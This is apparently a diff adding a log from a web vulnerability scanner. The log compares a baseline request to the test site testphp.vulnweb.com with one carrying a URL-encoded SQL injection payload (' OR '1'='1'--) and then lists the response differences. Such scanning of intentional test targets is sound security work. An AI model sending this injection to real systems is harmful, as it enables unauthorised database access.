@@ -1,0 +1,20 @@
+[baseline]
+GET http://testphp.vulnweb.com/listproducts.php?cat=wh-sqli-baseline
+status=200 elapsed_ms=614
+
+[candidate]
+GET http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+%271%27%3D%271%27--
+status=200 elapsed_ms=710
+
+[diff]
+status_changed=False
+body_changed=True
+body_length_delta=117
+elapsed_ms_delta=96
+similarity=0.9571
+added_headers=
+removed_headers=
+changed_headers=Date
+new_reflections=
+Body similarity dropped to 0.96
+Headers changed: Date
